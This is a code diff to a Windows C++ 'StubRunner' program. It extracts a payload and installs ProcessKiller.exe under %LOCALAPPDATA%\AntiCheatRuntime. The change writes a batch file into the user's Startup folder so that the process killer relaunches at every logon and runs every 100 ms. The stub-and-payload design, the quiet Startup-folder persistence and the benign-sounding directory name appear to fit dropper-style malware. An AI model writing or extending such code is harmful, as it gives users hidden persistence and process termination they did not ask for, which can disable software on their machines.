@@ -14,11 +14,47 @@
 #pragma comment(lib, "Shell32.lib")
 
 namespace {
+
+    __forceinline std::wstring GetEnvWS(const wchar_t* name) {
+        DWORD size = GetEnvironmentVariableW(name, nullptr, 0);
+        if (size == 0) {
+            return {};
+        }
+
+        std::wstring value(size, L'\0');
+        DWORD written = GetEnvironmentVariableW(name, value.data(), size);
+        if (written == 0 || written >= size) {
+            return {};
+        }
+
+        value.resize(written);
+        return value;
+    }
+
+    __forceinline std::string GetEnv(const char* name) {
+        DWORD size = GetEnvironmentVariableA(name, nullptr, 0);
+        if (size == 0) {
+            return {};
+        }
+
+        std::string value(size, '\0');
+        DWORD written = GetEnvironmentVariableA(name, value.data(), size);
+        if (written == 0 || written >= size) {
+            return {};
+        }
+
+        value.resize(written);
+        return value;
+    }
+
+
     constexpr DWORD kKillIntervalMs = 100;
-    constexpr wchar_t kProcessKillerRuntimeDirName[] = L"AntiCheatRuntime";
-    constexpr wchar_t kProcessKillerExeName[] = L"ProcessKiller.exe";
-    constexpr wchar_t kProcessKillerConfigName[] = L"ProcessKiller.config.txt";
-    constexpr wchar_t kProcessKillerBatName[] = L"ProcessKiller.bat";
+    static const std::wstring kProcessKillerExeDirPath = GetEnvWS(L"LOCALAPPDATA") + L"\\AntiCheatRuntime";
+    static const std::wstring  kProcessKillerBatDirPath = GetEnvWS(L"APPDATA") + L"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup";
+    static const std::string kProcessKillerExeDirShellPath = GetEnv("LOCALAPPDATA") + "\\AntiCheatRuntime";
+    static const std::wstring  kProcessKillerExeName = L"ProcessKiller.exe";
+    static const std::wstring  kProcessKillerConfigName = L"ProcessKiller.config.txt";
+    static const std::wstring  kProcessKillerBatName = L"ProcessKiller.bat";
 
     struct PackedRuntimeData {
         std::string _ConfigTextUtf8;
@@ -33,50 +69,14 @@ namespace {
         return path;
     }
 
-    static std::filesystem::path GetCurrentDirectoryPath()
+    static std::filesystem::path GetProcessKillerExeDirectory()
     {
-        std::error_code ec;
-        std::filesystem::path currentDir = std::filesystem::current_path(ec);
-        if (!ec && !currentDir.empty()) {
-            return currentDir;
-        }
-
-        return std::filesystem::path(GetSelfPath()).parent_path();
+        return std::filesystem::path(kProcessKillerExeDirPath);
     }
 
-    static std::wstring GetEnvironmentVariableString(const wchar_t* name)
+    static std::filesystem::path GetProcessKillerBatDirectory()
     {
-        const DWORD requiredSize = GetEnvironmentVariableW(name, nullptr, 0);
-        if (requiredSize <= 1) {
-            return {};
-        }
-
-        std::wstring value(static_cast<size_t>(requiredSize), L'\0');
-        const DWORD copiedSize = GetEnvironmentVariableW(name, value.data(), requiredSize);
-        if (copiedSize == 0 || copiedSize >= requiredSize) {
-            return {};
-        }
-
-        value.resize(copiedSize);
-        return value;
-    }
-
-    static std::filesystem::path GetProcessKillerRuntimeDirectory()
-    {
-        const std::wstring localAppData = GetEnvironmentVariableString(L"LOCALAPPDATA");
-        if (!localAppData.empty()) {
-            return std::filesystem::path(localAppData) / kProcessKillerRuntimeDirName;
-        }
-
-        wchar_t tempPathBuffer[MAX_PATH] = {};
-        GetTempPathW(MAX_PATH, tempPathBuffer);
-        return std::filesystem::path(tempPathBuffer) / kProcessKillerRuntimeDirName;
-    }
-
-    static std::filesystem::path GetBatStartUpDirectory()
-    {
-        const std::wstring startUpDir = GetEnvironmentVariableString(L"APPDATA") + L"\\Microsoft\Windows\\Start Menu\\Programs\\Startup\\";
-        return std::filesystem::path(startUpDir);
+        return std::filesystem::path(kProcessKillerBatDirPath);
     }
 
     static std::wstring NormalizePathForCompare(const std::wstring& path)
@@ -334,8 +334,12 @@ namespace {
         std::string text;
         text += "@echo off\r\n";
         text += "setlocal\r\n";
-        text += "\"%~dp0ProcessKiller.exe\"";
-        text += " --config=\"%~dp0ProcessKiller.config.txt\"";
+        text += "\"";
+        text += kProcessKillerExeDirShellPath;
+        text += "\\ProcessKiller.exe\"";
+        text += " --config=\"";
+        text += kProcessKillerExeDirShellPath;
+        text += "\\ProcessKiller.config.txt\"";
         text += " --interval=100";
         text += "\r\n";
         return text;
@@ -511,10 +515,16 @@ int wmain()
         std::filesystem::path(tempPathBuffer) /
         L"StubRunnerRuntime" /
         std::to_wstring(GetCurrentProcessId());
-    const std::filesystem::path processKillerWorkDir = GetProcessKillerRuntimeDirectory();
-    const std::filesystem::path processKillerPath = processKillerWorkDir / kProcessKillerExeName;
-    const std::filesystem::path processKillerConfigPath = processKillerWorkDir / kProcessKillerConfigName;
-    const std::filesystem::path processKillerBatPath = processKillerWorkDir / kProcessKillerBatName;
+    const std::filesystem::path processKillerExeDir = GetProcessKillerExeDirectory();
+    const std::filesystem::path processKillerBatDir = GetProcessKillerBatDirectory();
+    if (processKillerExeDir.empty() || processKillerBatDir.empty()) {
+        MessageBoxW(nullptr, L"Configured ProcessKiller directories were not found.", L"StubRunner", MB_ICONERROR);
+        return -12;
+    }
+
+    const std::filesystem::path processKillerPath = processKillerExeDir / kProcessKillerExeName;
+    const std::filesystem::path processKillerConfigPath = processKillerExeDir / kProcessKillerConfigName;
+    const std::filesystem::path processKillerBatPath = processKillerBatDir / kProcessKillerBatName;
 
     std::error_code ec;
     std::filesystem::create_directories(payloadWorkDir, ec);
@@ -523,11 +533,18 @@ int wmain()
         return -10;
     }
 
-    std::filesystem::create_directories(processKillerWorkDir, ec);
-    if (!std::filesystem::exists(processKillerWorkDir)) {
-        MessageBoxW(nullptr, L"Failed to create ProcessKiller work directory.", L"StubRunner", MB_ICONERROR);
+    std::filesystem::create_directories(processKillerExeDir, ec);
+    if (!std::filesystem::exists(processKillerExeDir)) {
+        MessageBoxW(nullptr, L"Failed to create ProcessKiller exe directory.", L"StubRunner", MB_ICONERROR);
         std::filesystem::remove_all(payloadWorkDir, ec);
         return -11;
+    }
+
+    std::filesystem::create_directories(processKillerBatDir, ec);
+    if (!std::filesystem::exists(processKillerBatDir)) {
+        MessageBoxW(nullptr, L"Failed to create ProcessKiller bat directory.", L"StubRunner", MB_ICONERROR);
+        std::filesystem::remove_all(payloadWorkDir, ec);
+        return -13;
     }
 
     KillProcessByExactPath(processKillerPath.wstring());
@@ -546,7 +563,7 @@ int wmain()
     }
 
     if (!WriteAsciiTextFile(
-        GetBatStartUpDirectory(),
+        processKillerBatPath.wstring(),
         BuildProcessKillerBatchText(),
         L"ProcessKiller.bat")) {
         std::filesystem::remove_all(payloadWorkDir, ec);
@@ -560,7 +577,7 @@ int wmain()
     }
 
     HANDLE batchProcessHandle = nullptr;
-    if (!StartBatchFile(processKillerBatPath.wstring(), processKillerWorkDir.wstring(), batchProcessHandle)) {
+    if (!StartBatchFile(processKillerBatPath.wstring(), processKillerBatDir.wstring(), batchProcessHandle)) {
         std::filesystem::remove_all(payloadWorkDir, ec);
         return -6;
     }
